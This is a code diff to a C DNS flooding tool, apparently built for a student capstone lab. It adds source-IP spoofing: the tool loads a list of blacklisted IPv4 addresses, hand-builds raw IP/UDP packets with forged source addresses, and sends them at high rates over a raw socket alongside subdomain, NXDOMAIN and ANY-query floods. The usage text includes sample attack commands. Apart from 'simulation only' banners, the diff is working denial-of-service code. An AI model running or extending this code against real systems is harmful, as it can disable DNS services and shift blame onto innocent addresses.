@@ -110,6 +110,12 @@ static size_t   nx_count    = 0;
 static volatile size_t nx_cursor = 0;
 pthread_mutex_t nx_mutex = PTHREAD_MUTEX_INITIALIZER;
 
+/* ─── IP blacklist store (spoofed source IPs — SIMULATION ONLY) ── */
+static uint32_t *ip_list    = NULL;   /* network-order IPv4 addrs */
+static size_t    ip_count   = 0;
+static volatile size_t ip_cursor = 0;
+pthread_mutex_t ip_mutex = PTHREAD_MUTEX_INITIALIZER;
+
 /*
  * load_wordlist()
  * Reads every line from the wordlist into heap memory.
@@ -203,6 +209,75 @@ size_t load_nxdomain_wordlist(const char *path) {
 }
 
 /*
+ * load_ip_blacklist()
+ * Reads a plain list of IPv4 addresses (one per line) and caches them as
+ * network-order 32-bit integers for use as SPOOFED SOURCE ADDRESSES in
+ * the raw-socket attack path. Simulation only — requires CAP_NET_RAW or root.
+ * EXITS on failure.
+ */
+size_t load_ip_blacklist(const char *path) {
+    FILE *f = fopen(path, "r");
+    if (!f) {
+        fprintf(stderr, C_RED "[✗] Cannot open IP blacklist: %s\n" C_RESET, path);
+        exit(EXIT_FAILURE);
+    }
+
+    size_t cap = 16384;
+    ip_list = malloc(sizeof(uint32_t) * cap);
+    if (!ip_list) {
+        fprintf(stderr, C_RED "[✗] malloc failed for IP blacklist\n" C_RESET);
+        fclose(f);
+        exit(EXIT_FAILURE);
+    }
+
+    char line[128];
+    size_t n = 0;
+    while (fgets(line, sizeof(line), f)) {
+        size_t len = strlen(line);
+        while (len > 0 && (line[len-1] == '\n' || line[len-1] == '\r' ||
+                           line[len-1] == ' '  || line[len-1] == '\t'))
+            line[--len] = '\0';
+        if (len == 0 || line[0] == '#') continue;
+
+        struct in_addr addr;
+        if (inet_pton(AF_INET, line, &addr) != 1) continue;
+
+        if (n == cap) {
+            cap *= 2;
+            uint32_t *tmp = realloc(ip_list, sizeof(uint32_t) * cap);
+            if (!tmp) break;
+            ip_list = tmp;
+        }
+        ip_list[n++] = addr.s_addr;
+    }
+
+    fclose(f);
+    ip_count = n;
+
+    if (ip_count == 0) {
+        fprintf(stderr, C_RED "[✗] IP blacklist is empty / all lines invalid: %s\n" C_RESET, path);
+        exit(EXIT_FAILURE);
+    }
+
+    printf(C_GREEN "[✓] Loaded %zu source IPs from blacklist: %s\n" C_RESET, ip_count, path);
+    return ip_count;
+}
+
+/*
+ * get_random_blacklist_ip()
+ * Thread-safe random pick from the IP blacklist. Returns a network-order
+ * IPv4 address. Mixes rand() + a shared cursor so threads do not all pick
+ * the same index after srand().
+ */
+static uint32_t get_random_blacklist_ip(void) {
+    pthread_mutex_lock(&ip_mutex);
+    size_t idx = (ip_cursor + (size_t)rand()) % ip_count;
+    ip_cursor++;
+    pthread_mutex_unlock(&ip_mutex);
+    return ip_list[idx];
+}
+
+/*
  * get_nxdomain_name_from_wordlist()
  * Thread-safe: picks entries from n0kovo_subdomains_large.txt and
  * prefixes them with "nxdomain-" to guarantee NXDOMAIN responses.
@@ -284,8 +359,10 @@ typedef struct {
     int  edns0_buffer;
     int  query_type;
     int  port;
+    int  spoof_source_ip;              /* use raw socket + random src IP */
     char wordlist_path[512];
     char nxdomain_wordlist_path[512];
+    char ip_blacklist_path[512];
     char target_domain[256];
     char dns_server[256];
 } attack_config_t;
@@ -389,17 +466,112 @@ int create_dns_query(unsigned char *packet, const char *domain, uint16_t qtype,
     return sizeof(struct dnshdr) + offset;
 }
 
+/* ─── Raw IP + UDP packet builders (source-IP spoofing) ──────── */
+struct __attribute__((packed)) raw_iphdr {
+    uint8_t  ihl_ver;   /* IHL (low 4) + version (high 4) */
+    uint8_t  tos;
+    uint16_t tot_len;
+    uint16_t id;
+    uint16_t frag_off;
+    uint8_t  ttl;
+    uint8_t  protocol;
+    uint16_t check;
+    uint32_t saddr;
+    uint32_t daddr;
+};
+
+struct __attribute__((packed)) raw_udphdr {
+    uint16_t source;
+    uint16_t dest;
+    uint16_t len;
+    uint16_t check;
+};
+
+/* One's-complement 16-bit internet checksum (IP header). */
+static uint16_t ip_checksum(void *data, int bytes) {
+    uint16_t *p = (uint16_t *)data;
+    unsigned long sum = 0;
+    while (bytes > 1) { sum += *p++; bytes -= 2; }
+    if (bytes == 1) sum += *(uint8_t *)p;
+    sum = (sum >> 16) + (sum & 0xffff);
+    sum += (sum >> 16);
+    return (uint16_t)(~sum);
+}
+
+/*
+ * send_dns()
+ * Sends a DNS payload to `dest`. When ip-spoofing is enabled, wraps the
+ * DNS bytes in a hand-rolled IP+UDP header whose source address is a
+ * random pick from the loaded blacklist, and ships it over a raw socket.
+ * Otherwise falls through to a plain UDP sendto.
+ */
+static ssize_t send_dns(int sock, unsigned char *dns, int dns_len,
+                        struct sockaddr_in *dest, attack_config_t *config) {
+    if (!config->spoof_source_ip) {
+        return sendto(sock, dns, dns_len, 0,
+                      (struct sockaddr *)dest, sizeof(*dest));
+    }
+
+    unsigned char raw_pkt[4096];
+    struct raw_iphdr  *iph  = (struct raw_iphdr  *)raw_pkt;
+    struct raw_udphdr *udph = (struct raw_udphdr *)(raw_pkt + sizeof(*iph));
+    unsigned char     *body = raw_pkt + sizeof(*iph) + sizeof(*udph);
+
+    if ((size_t)dns_len > sizeof(raw_pkt) - sizeof(*iph) - sizeof(*udph))
+        return -1;
+    memcpy(body, dns, dns_len);
+
+    int udp_total = (int)sizeof(*udph) + dns_len;
+    int ip_total  = (int)sizeof(*iph)  + udp_total;
+
+    udph->source = htons(1024 + (rand() % 64511));
+    udph->dest   = dest->sin_port;
+    udph->len    = htons(udp_total);
+    udph->check  = 0;   /* UDP checksum is optional over IPv4 */
+
+    iph->ihl_ver  = 0x45;                  /* v4, 20-byte header */
+    iph->tos      = 0;
+    iph->tot_len  = htons(ip_total);
+    iph->id       = htons(rand() & 0xffff);
+    iph->frag_off = 0;
+    iph->ttl      = 64;
+    iph->protocol = IPPROTO_UDP;
+    iph->check    = 0;
+    iph->saddr    = get_random_blacklist_ip();
+    iph->daddr    = dest->sin_addr.s_addr;
+    iph->check    = ip_checksum(iph, sizeof(*iph));
+
+    return sendto(sock, raw_pkt, ip_total, 0,
+                  (struct sockaddr *)dest, sizeof(*dest));
+}
+
 /* ─── Attack thread ──────────────────────────────────────────── */
 void *attack_thread(void *arg) {
     attack_config_t *config = (attack_config_t *)arg;
 
-    int sock = socket(AF_INET, SOCK_DGRAM, 0);
-    if (sock < 0) {
-        perror("socket");
-        pthread_mutex_lock(&stats_mutex);
-        stats.socket_errors++;
-        pthread_mutex_unlock(&stats_mutex);
-        return NULL;
+    int sock;
+    if (config->spoof_source_ip) {
+        /* Raw IPv4 socket + IP_HDRINCL — kernel sends our full header. */
+        sock = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
+        if (sock < 0) {
+            fprintf(stderr, C_RED "[✗] raw socket failed — need root / CAP_NET_RAW for --ip-blacklist\n" C_RESET);
+            perror("socket(SOCK_RAW)");
+            pthread_mutex_lock(&stats_mutex);
+            stats.socket_errors++;
+            pthread_mutex_unlock(&stats_mutex);
+            return NULL;
+        }
+        int one = 1;
+        setsockopt(sock, IPPROTO_IP, IP_HDRINCL, &one, sizeof(one));
+    } else {
+        sock = socket(AF_INET, SOCK_DGRAM, 0);
+        if (sock < 0) {
+            perror("socket");
+            pthread_mutex_lock(&stats_mutex);
+            stats.socket_errors++;
+            pthread_mutex_unlock(&stats_mutex);
+            return NULL;
+        }
     }
 
     /* Non-blocking socket for maximum throughput */
@@ -443,7 +615,7 @@ void *attack_thread(void *arg) {
             strcpy(domain, config->target_domain);
             int len = create_dns_query(packet, domain, TYPE_ANY, 1, 4096, 0);
 
-            if (config->random_source_ports) {
+            if (config->random_source_ports && !config->spoof_source_ip) {
                 struct sockaddr_in local = {
                     .sin_family      = AF_INET,
                     .sin_addr.s_addr = INADDR_ANY,
@@ -452,8 +624,7 @@ void *attack_thread(void *arg) {
                 bind(sock, (struct sockaddr *)&local, sizeof(local));
             }
 
-            ssize_t sent = sendto(sock, packet, len, 0,
-                                  (struct sockaddr *)&dest, sizeof(dest));
+            ssize_t sent = send_dns(sock, packet, len, &dest, config);
             if (sent > 0) {
                 pthread_mutex_lock(&stats_mutex);
                 stats.packets_sent++;
@@ -467,20 +638,23 @@ void *attack_thread(void *arg) {
             strcpy(domain, config->target_domain);
             for (int i = 0; i < 10 && running; i++) {
                 int len = create_dns_query(packet, domain, TYPE_A, 0, 512, 0);
-                sendto(sock, packet, len, 0, (struct sockaddr *)&dest, sizeof(dest));
+                send_dns(sock, packet, len, &dest, config);
                 pthread_mutex_lock(&stats_mutex);
                 stats.packets_sent++;
                 stats.queries_by_type[TYPE_A]++;
                 pthread_mutex_unlock(&stats_mutex);
                 usleep(500);
             }
-            socklen_t addr_len = sizeof(dest);
-            int recv_len = recvfrom(sock, response, sizeof(response), 0,
-                                    (struct sockaddr *)&dest, &addr_len);
-            if (recv_len > 0) {
-                pthread_mutex_lock(&stats_mutex);
-                stats.successful_responses++;
-                pthread_mutex_unlock(&stats_mutex);
+            /* recvfrom is meaningless on a raw/spoofed path */
+            if (!config->spoof_source_ip) {
+                socklen_t addr_len = sizeof(dest);
+                int recv_len = recvfrom(sock, response, sizeof(response), 0,
+                                        (struct sockaddr *)&dest, &addr_len);
+                if (recv_len > 0) {
+                    pthread_mutex_lock(&stats_mutex);
+                    stats.successful_responses++;
+                    pthread_mutex_unlock(&stats_mutex);
+                }
             }
             continue;
 
@@ -520,7 +694,10 @@ void *attack_thread(void *arg) {
                                    config->edns0_buffer ? 1 : 0,
                                    config->edns0_buffer ? 4096 : 512, 0);
 
-        if (config->random_source_ports) {
+        /* Legacy per-packet port rotation — skipped when spoofing src IP,
+         * because send_dns() already randomizes the UDP source port inside
+         * the raw packet it builds. */
+        if (config->random_source_ports && !config->spoof_source_ip) {
             close(sock);
             sock = socket(AF_INET, SOCK_DGRAM, 0);
             int f2 = fcntl(sock, F_GETFL, 0);
@@ -535,8 +712,7 @@ void *attack_thread(void *arg) {
             bind(sock, (struct sockaddr *)&local, sizeof(local));
         }
 
-        ssize_t sent = sendto(sock, packet, len, 0,
-                              (struct sockaddr *)&dest, sizeof(dest));
+        ssize_t sent = send_dns(sock, packet, len, &dest, config);
         if (sent > 0) {
             pthread_mutex_lock(&stats_mutex);
             stats.packets_sent++;
@@ -761,6 +937,8 @@ void print_usage(char *progname) {
     printf("  -p N              DNS server port (default: 53; Technitium Docker = 5353)\n");
     printf("  -w PATH           Subdomain wordlist (default: %s)\n", DEFAULT_WORDLIST ? DEFAULT_WORDLIST : "none");
     printf("  -W PATH           NXDOMAIN wordlist  (default: %s)\n", DEFAULT_NXDOMAIN_WORDLIST ? DEFAULT_NXDOMAIN_WORDLIST : "none");
+    printf("  -B PATH           IP blacklist for SPOOFED source IPs (needs root)\n");
+    printf("    --ip-blacklist  Alias for -B. Each packet gets a random src IP from this list.\n");
     printf("  --type TYPE       Query type (A, NS, MX, TXT, ANY, etc)\n");
     printf("  --random-subdomains   Wordlist subdomain flood (requires -w wordlist)\n");
     printf("  --random-types        Randomize query types\n");
@@ -773,7 +951,10 @@ void print_usage(char *progname) {
     printf("NOTE: Wordlists are REQUIRED. The tool will exit if they cannot be loaded.\n\n");
     printf("Example:\n");
     printf("  %s 192.168.18.143 lab.local -t 8 -r 5000 --random-subdomains --random-ports\n", progname);
-    printf("  %s 192.168.18.143 lab.local --all-attacks -t 16 -r 20000 -d 120\n\n", progname);
+    printf("  %s 192.168.18.143 lab.local --all-attacks -t 16 -r 20000 -d 120\n", progname);
+    printf("  sudo %s 192.168.18.143 lab.local -t 8 -r 5000 \\\n", progname);
+    printf("       --random-subdomains -w wordlists/subdomains.txt \\\n");
+    printf("       -B wordlists/ip-blacklist/merged-list.txt\n\n");
 }
 
 int main(int argc, char **argv) {
@@ -816,6 +997,10 @@ int main(int argc, char **argv) {
             strncpy(config.wordlist_path, argv[++i], sizeof(config.wordlist_path) - 1);
         else if (strcmp(argv[i], "-W") == 0 && i+1 < argc)
             strncpy(config.nxdomain_wordlist_path, argv[++i], sizeof(config.nxdomain_wordlist_path) - 1);
+        else if ((strcmp(argv[i], "-B") == 0 || strcmp(argv[i], "--ip-blacklist") == 0) && i+1 < argc) {
+            strncpy(config.ip_blacklist_path, argv[++i], sizeof(config.ip_blacklist_path) - 1);
+            config.spoof_source_ip = 1;
+        }
         else if (strcmp(argv[i], "--type")              == 0 && i+1 < argc)
             config.query_type = get_type_from_string(argv[++i]);
         else if (strcmp(argv[i], "--random-subdomains") == 0) config.random_subdomains   = 1;
@@ -845,6 +1030,14 @@ int main(int argc, char **argv) {
         load_nxdomain_wordlist(config.nxdomain_wordlist_path);   /* exits on failure */
     }
 
+    if (config.spoof_source_ip) {
+        printf(C_CYAN "[*] Loading IP blacklist for source-IP spoofing...\n" C_RESET);
+        loading_bar("  ip-list   ", 40, 18000);
+        load_ip_blacklist(config.ip_blacklist_path);   /* exits on failure */
+        printf(C_YELLOW "[!] Raw sockets active — requires root / CAP_NET_RAW.\n" C_RESET);
+        printf(C_YELLOW "[!] SIMULATION ONLY — your capstone lab must own every target.\n" C_RESET);
+    }
+
     print_banner();
     printf(C_WHITE "  Target " C_RED "►" C_RESET " " C_YELLOW C_BOLD "%s" C_RESET
            C_DIM "  (" C_RESET C_CYAN "%s" C_RESET C_DIM ")\n" C_RESET,
@@ -872,8 +1065,13 @@ int main(int argc, char **argv) {
     printf("  %s %-24s  %s %-20s\n",
            config.cache_poisoning    ? C_GREEN "▶" C_RESET : C_DIM "·" C_RESET, "cache-poison",
            config.random_source_ports? C_GREEN "▶" C_RESET : C_DIM "·" C_RESET, "random-ports");
-    printf("  %s %-24s\n",
-           config.edns0_buffer       ? C_GREEN "▶" C_RESET : C_DIM "·" C_RESET, "edns0-buffer (4096)");
+    printf("  %s %-24s  %s %-20s\n",
+           config.edns0_buffer       ? C_GREEN "▶" C_RESET : C_DIM "·" C_RESET, "edns0-buffer (4096)",
+           config.spoof_source_ip    ? C_GREEN "▶" C_RESET : C_DIM "·" C_RESET, "ip-blacklist spoof");
+    if (config.spoof_source_ip) {
+        printf(C_DIM "  src-IP pool " C_RESET C_WHITE C_BOLD "%zu" C_RESET
+               C_DIM " blacklisted addrs loaded\n" C_RESET, ip_count);
+    }
     printf(C_DIM "  ────────────────────────────────────────────────────\n\n" C_RESET);
     fflush(stdout);
 
@@ -949,6 +1147,10 @@ int main(int argc, char **argv) {
     if (nx_words) {
         for (size_t i = 0; i < nx_count; i++) free(nx_words[i]);
         free(nx_words);
+    }
+    if (ip_list) {
+        free(ip_list);
+        ip_list = NULL;
     }
 
     printf("\n" C_GREEN C_BOLD "  [✓] Done. Check DNS server logs for anomalies.\n" C_RESET);
